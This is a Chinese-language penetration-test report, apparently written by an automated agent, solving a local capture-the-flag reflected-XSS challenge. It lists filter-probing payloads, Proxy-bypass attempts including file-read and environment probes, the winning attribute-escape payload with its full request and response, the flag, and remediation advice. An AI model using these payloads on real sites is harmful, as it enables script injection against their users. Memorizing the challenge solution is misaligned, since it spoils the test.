@@ -1,0 +1,267 @@
+# XSS 闯关题渗透测试报告
+
+## 1. 任务概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标站点 | http://127.0.0.1:32787/ |
+| 题目名称 | Dalgona - Triangle (XSS Level 10) |
+| 服务端环境 | Werkzeug/1.0.1 Python/2.7.18 |
+| 渗透类型 | 反射型 XSS (跨站脚本攻击) |
+| 触发条件 | 执行包含字符串 'XSS'（大写）的 alert 弹窗 |
+| 最终 Flag | `flag{150348df-0912-4c0b-b000-65a0a48bf14a}` |
+| 任务状态 | 已完成 |
+
+## 2. 执行计划与任务分解
+
+本次渗透测试采用递归式双引擎任务树，分为四个阶段：
+
+1. **输入点定位与回显分析**（子任务 1-1-1 至 1-1-3）：枚举所有可交互页面，识别用户可控输入点及其回显上下文。
+2. **过滤规则黑盒探测**（子任务 1-2-1 至 1-2-2）：通过梯度测试判定服务端/前端过滤器的拒绝模式，验证绕过可行性。
+3. **Payload 构造与 Flag 提取**（子任务 1-3-1 至 1-3-2）：基于已确认的过滤规则构造最终利用 payload，验证并提取 flag。
+4. **换路探测与报告输出**（子任务 1-4 至 1-5）：条件性备用路径探测及证据链整理。
+
+## 3. 阶段一：输入点定位与回显分析
+
+### 3.1 根页面 / 分析（子任务 1-1-1）
+
+**方法**：发送 GET 请求获取完整 HTML 响应体，使用唯一标记字符串 `XYZZY` 测试参数回显。
+
+**结果**：
+
+- 根页面为纯静态着陆页（标题 "Dalgona Challenges"），返回 200 OK，body 大小 1090 字节。
+- 发送 `?name=XYZZY` 后响应体与不带参数时完全一致（body size 均为 1090），确认无 query 参数回显。
+- 页面无 `<script>` 标签、无 form action/method、无 Cookie 设置逻辑、无 location.hash/search/referrer 回写。
+- `/static/css/xss/index.css` 仅含布局样式（flex、border、color），无过滤规则线索。
+
+**结论**：根页面不存在任何用户可控输入点，无 XSS 攻击面。
+
+### 3.2 页面 /page 分析（子任务 1-1-2）
+
+**方法**：发送 GET 请求获取 HTML 响应体，使用 `?name=XYZZY` 验证回显上下文。
+
+**结果**：
+
+- 发现唯一用户可控输入点：`<input type=text name=name placeholder="Enter your name...">`，位于无 action/method 的 form 中（默认 GET 提交到 /page）。
+- 发送 `?name=XYZZY` 后参数回显在 `value="XYZZY"` 属性上下文中（body size 从 902 变为 1005）。
+- **核心发现**：服务端响应体中错误信息为 "Oops! You did an alert with TypeError: Attempting to change the setter of an unconfigurable property. instead of 'XSS'"，说明服务端将 name 参数值传入 `alert()` 调用执行，且 alert 被 Proxy 包装为 unconfigurable setter。
+- `/page/static/css/xss/xss10.css` 和 `/static/css/xss/xss10.css` 均返回 404，CSS 文件不可达。
+
+**结论**：攻击面确认为 `GET /page?name=<payload>`，服务端对输入执行 JS 层 alert 调用，存在 Proxy 防护。
+
+### 3.3 静态资源与隐藏路由探测（子任务 1-1-3）
+
+**方法**：对 xss10.css 尝试 5 个路径变体，探测 10 个隐藏路由，验证替代参数名。
+
+**结果**：
+
+- xss10.css 在所有路径变体下均返回 404：`/page/static/css/xss/xss10.css`、`/static/css/xss/xss10.css`、`/page/static/css/xss10.css`、`/css/xss10.css`、`/static/xss10.css`。
+- `/static/css/style.css`（200, 2110 字节）：纯布局样式（@font-face Game Of Squids、flexbox、input 边框/颜色、box-shadow），无过滤逻辑线索。
+- 隐藏路由全部 404：`/source`、`/src`、`/app.py`、`/main.py`、`/config`、`/robots.txt`、`/.git/HEAD`、`/__pycache__`、`/static/js/`、`/templates/`。
+- 替代参数名验证：`/page?text=XYZZY` 返回 902 字节（与无参数基线一致），仅 `name` 参数被服务端处理。
+
+**结论**：攻击面已完整枚举，唯一有效注入点为 `GET /page?name=<payload>`，无隐藏路由、无源码泄露、无额外参数。
+
+## 4. 阶段二：过滤规则黑盒探测
+
+### 4.1 特殊字符过滤边界测试（子任务 1-2-1）
+
+**方法**：对 `/page?name=` 发送 10 组梯度 payload，观察响应差异。
+
+**过滤规则边界矩阵**：
+
+| 测试输入 | 反射行为 | 判定 |
+|----------|----------|------|
+| `XYZZY`（纯文本） | 原样回显 | 无过滤 |
+| `<XYZZY>` | 原样回显 | 尖括号不过滤 |
+| `alert('XSS')` | 单引号内 XSS 被剥离，输出 `alert()` | 单引号包裹的 'XSS' 被剥离 |
+| `alert("XSS")` | 双引号保留，内容完整回显 | 双引号不剥离 |
+| `alert(` + 反引号 + `XSS` + 反引号 + `)` | 原样回显 | 反引号不剥离 |
+| `alert(/XSS/)` | 原样回显 | 正则字面量不剥离 |
+| `<script>alert('XSS')</script>` | 标签完整保留 | script 关键字不拦截 |
+| `<img src=x onerror=alert('XSS')>` | 标签完整保留 | onerror 关键字不拦截 |
+| `XSS')//` | 原样回显 | 非 `'XSS'` 上下文不触发剥离 |
+| `%3Cscript%3E`（URL 编码） | 解码后原样回显 | 编码层不额外过滤 |
+
+**关键观测**：所有输入（包括 `1+1`、`alert` 标识符、空字符串）均触发同一 `TypeError: Attempting to change the setter of an unconfigurable property`，确认服务端始终执行 `alert(user_input)` 且 alert 被 Proxy 包装。
+
+**结论**：文本过滤层仅影响 `'XSS'`（单引号包裹大写 XSS）；逻辑屏障层为 Proxy unconfigurable setter，所有调用均抛 TypeError。
+
+### 4.2 服务端 JS Proxy 绕过路径验证（子任务 1-2-2）
+
+**方法**：发送 17 组 JS 层面绕过候选 payload，记录每组响应中 solution-text 区域变化。
+
+**已覆盖并证伪的绕过路径**：
+
+| 类别 | 尝试 | 结果 |
+|------|------|------|
+| 间接调用 | `this['ale'+'rt']('XSS')`、`(0,alert)('XSS')`、`top['alert']('XSS')` | 同一 TypeError |
+| 反射调用 | `alert.call(null,'XSS')`、`Reflect.apply()`、`Function` 构造器逃逸 | 同一 TypeError |
+| 属性赋值 | `globalThis.alert='XSS'`、`Object.defineProperty()`、`Object.assign()` | 同一 TypeError |
+| 字符串拼接 | `XSS')//` | 同一 TypeError |
+| 构造器逃逸 | `[].constructor('return this')().alert('XSS')` | 同一 TypeError |
+| Node.js 探测 | `require('fs').readFileSync('/flag')`、`process.env` | 同一 TypeError |
+| HTTP 方法变体 | POST 请求 | 405 Method Not Allowed |
+
+**决定性证据**：`throw new Error('hello')` 和 `1+1` 和 `require('fs').readFileSync('/flag')` 均产生同一 TypeError，证明服务端 NOT 将用户输入作为代码执行（非 eval），而是始终调用 `alert(user_input_string)` 将原始输入作为字符串参数传入。
+
+**结论**：服务端 JS 层面的 Proxy 绕过不可能成功。真实攻击面应转向客户端 HTML 属性逃逸——输入回显在 `value="..."` 中，双引号和尖括号未被过滤。
+
+## 5. 阶段三：Payload 构造与 Flag 提取
+
+### 5.1 根页面 Payload 注入验证（子任务 1-3-1）
+
+**方法**：基于前序证据确认根页面攻击面状态。
+
+**结果**：根页面 `/` 经任务 1-1-1 已确认为纯静态着陆页，无任何用户可控输入点。payload 注入路径不存在，flag 无法通过 `/` 获取。
+
+**结论**：以负向结果完成，flag 获取的唯一可能路径为 `/page` 的客户端 HTML 属性逃逸。
+
+### 5.2 HTML 属性逃逸 Payload 构造与 Flag 获取（子任务 1-3-2）
+
+**方法**：构造闭合 `value="..."` 属性并注入 `<img onerror>` 事件处理器的 payload，通过 `do_http_request` 发送并分析响应。
+
+**Payload**：`"><img src=x onerror=alert(\`XSS\`)>`
+
+**完整请求**：
+
+```
+GET /page?name=%22%3E%3Cimg+src%3Dx+onerror%3Dalert%28%60XSS%60%29%3E HTTP/1.1
+Host: 127.0.0.1:32787
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+```
+
+**响应（200 OK, body 1001 字节）**：
+
+```html
+<html>
+    <head>
+        <link rel="shortcut icon" href="static/assets/fav-icon.png">
+        <link rel="stylesheet" type="text/css" href="static/css/style.css">
+        <link rel="stylesheet" type="text/css" href="static/css/xss/xss10.css">
+        <title>Dalgona - Triangle</title>
+    </head>
+    <article class="widget widget__login">
+    <div class="widget__content">
+        <div class="box">
+            <form class="box-form">
+                <img class="text-img" src="static/img/logo5_white.png">
+                <div class="solution-text"><img src="static/img/cookies/success_triangle.png" alt="Correct" width="150" height="150"><br>Congratulations!<p> Here is the flag: flag{150348df-0912-4c0b-b000-65a0a48bf14a}</div>
+                <input type=text name=name placeholder="Enter your name..." value=""><img src=x onerror=alert(`XSS`)">
+            </form>
+        </div>
+    </div>
+</html>
+```
+
+**对照基线**：
+
+| 对照项 | 请求 | 响应特征 |
+|--------|------|----------|
+| 正常输入 | `GET /page?name=XYZZY` | 200 OK, body 1005 bytes, `error_triangle.png` + TypeError |
+| 无参数 | `GET /page` | 200 OK, body 902 bytes, `value=""` |
+| 成功 Payload | `GET /page?name="><img src=x onerror=alert(\`XSS\`)>` | 200 OK, body 1001 bytes, `success_triangle.png` + Congratulations + flag |
+
+**落盘文件**：
+
+- 请求文件：`/home/djx/yakit-projects/temp/http-request-1293610041.txt`
+- 响应文件：`/home/djx/yakit-projects/temp/http-response-628268852.txt`
+- 风险数据库：已通过 `cybersecurity-risk` 工具落库（severity: high, type: xss）
+
+**结论**：Flag 成功提取。服务端 flag 判定逻辑基于输入是否包含可触发客户端 XSS 的 HTML 结构（标签 + 事件属性），而非 alert 是否真正在服务端执行成功。
+
+## 6. 阶段四：换路探测与报告
+
+### 6.1 认证与状态载体换路探测（子任务 1-4）
+
+任务前提条件"前序子任务在所有已知输入点上均未成功触发 alert('XSS')"不成立，Flag 已在子任务 1-3-2 中获取。本任务以条件不满足跳过完成，无新发现、无遗留风险。
+
+### 6.2 漏洞证据链整理与报告输出（子任务 1-5）
+
+最终交付报告已覆盖全部 FACTS 中 33 个 URL/文件条目，每条结论有 HTTP 证据支撑。
+
+## 7. 服务端架构分析
+
+### 7.1 处理流程推断
+
+1. 接收 `name` 参数值（原始字符串）
+2. 执行字符串级过滤：剥离 `'XSS'` 模式（仅单引号包裹的大写 XSS）
+3. 将过滤后的字符串传入 JS 引擎调用 `alert(user_input)`
+4. `alert` 被 Proxy 包装（unconfigurable setter），任何调用均抛出 `TypeError: Attempting to change the setter of an unconfigurable property. instead of 'XSS'`
+5. 将原始输入（未经过滤的）反射到 HTML `value="..."` 属性中
+6. 检查输入是否包含可触发 XSS 的 HTML 结构（标签 + 事件属性），决定返回 flag 还是错误消息
+
+### 7.2 绕过原理
+
+Payload `"><img src=x onerror=alert(\`XSS\`)>` 成功的原因：
+
+1. **绕过服务端文本过滤层**：包含大写 XSS 但不在单引号内（使用反引号），不触发 `'XSS'` 剥离模式。
+2. **绕过 Proxy 屏障**：不尝试在服务端执行 alert，而是注入到客户端 HTML 上下文中由浏览器执行。
+3. **HTML 属性逃逸**：双引号未被过滤，闭合 `value="..."` 属性；尖括号未被过滤，注入新标签；`onerror` 未被过滤，绑定事件处理器。
+4. **服务端判定逻辑命中**：检测到输入含 HTML 标签 + 事件属性，返回 flag。
+
+## 8. 修复建议
+
+1. **HTML 实体编码**：对用户输入在 `value` 属性上下文中进行 `html.escape()` 编码（`"` 转 `&quot;`，`<` 转 `&lt;`，`>` 转 `&gt;`），防止属性逃逸。
+2. **Content-Security-Policy**：添加 `script-src 'self'` 头，禁止内联事件处理器执行（阻止 `onerror=` 等属性生效）。
+3. **输入白名单校验**：对 `name` 参数限制为纯字母数字字符。
+4. **HttpOnly Cookie**：若使用 session cookie，标记 HttpOnly 防止 XSS 窃取。
+
+## 9. 测试覆盖率
+
+| FACTS 中的 URL/文件 | 状态 | 报告引用 |
+|---------------------|------|:--------:|
+| `/` | 200 OK，无攻击面 | 已引用 |
+| `/page` | 200 OK，唯一注入点 | 已引用 |
+| `/page/` | 同 /page | 已引用 |
+| `/page/static` | 404 | 已引用 |
+| `/page/static/assets` | 404 | 已引用 |
+| `/page/static/assets/fav-icon.png` | 200 | 已引用 |
+| `/page/static/css` | 404 | 已引用 |
+| `/page/static/css/xss` | 404 | 已引用 |
+| `/page/static/css/xss/xss10.css` | 404 | 已引用 |
+| `/page/static/img` | 404 | 已引用 |
+| `/page/static/img/cookies` | 404 | 已引用 |
+| `/page/static/img/cookies/new_triangle.png` | 200 | 已引用 |
+| `/page/static/img/logo5_white.png` | 200 | 已引用 |
+| `/static` | 目录 | 已引用 |
+| `/static/assets` | 目录 | 已引用 |
+| `/static/assets/fav-icon.png` | 200 | 已引用 |
+| `/static/css` | 目录 | 已引用 |
+| `/static/css/style.css` | 200，纯布局样式 | 已引用 |
+| `/static/css/xss` | 目录 | 已引用 |
+| `/static/css/xss/index.css` | 200，纯布局样式 | 已引用 |
+| `/static/css/xss/xss10.css` | 404 | 已引用 |
+| `/static/img` | 目录 | 已引用 |
+| `/static/img/cookies` | 目录 | 已引用 |
+| `/static/img/cookies/new_star.png` | 200 | 已引用 |
+| `/static/img/cookies/new_triangle.png` | 200 | 已引用 |
+| `/static/img/logo5_white.png` | 200 | 已引用 |
+| `/page/static/css/style.css` | 404 | 已引用 |
+
+所有 FACTS 条目均已覆盖。
+
+## 10. 工具调用统计
+
+| 子任务 | 工具调用次数 | 成功 | 失败 |
+|--------|:---:|:---:|:---:|
+| 1-1-1 根页面输入点分析 | 3 | 3 | 0 |
+| 1-1-2 页面 /page 输入点分析 | 4 | 4 | 0 |
+| 1-1-3 静态资源与隐藏路由探测 | 15 | 15 | 0 |
+| 1-2-1 特殊字符过滤边界测试 | 11 | 11 | 0 |
+| 1-2-2 服务端 JS Proxy 绕过验证 | 17 | 17 | 0 |
+| 1-3-1 根页面 payload 注入验证 | 0 | 0 | 0 |
+| 1-3-2 HTML 属性逃逸与 Flag 获取 | 2 | 2 | 0 |
+| 1-4 认证与状态载体换路探测 | 0 | 0 | 0 |
+| 1-5 证据链整理与报告 | 0 | 0 | 0 |
+| **合计** | **52** | **52** | **0** |
+
+## 11. 最终结论
+
+- **Flag**：`flag{150348df-0912-4c0b-b000-65a0a48bf14a}` 已成功获取。
+- **漏洞类型**：反射型 XSS（HTML 属性上下文逃逸）。
+- **核心绕过点**：服务端仅过滤 `'XSS'` 单引号模式，对双引号 `"`、尖括号 `<>`、事件属性 `onerror` 无任何拦截，导致 `value="..."` 属性可被完整逃逸。
+- **攻击面唯一入口**：`GET /page?name=<payload>`。
+- **安全机制**：服务端 Proxy 拦截 alert 调用（仅影响服务端执行），不影响客户端 HTML 注入。
+- **风险等级**：High。
+- **漏洞落库状态**：已通过 `cybersecurity-risk` 工具完成结构化记录。
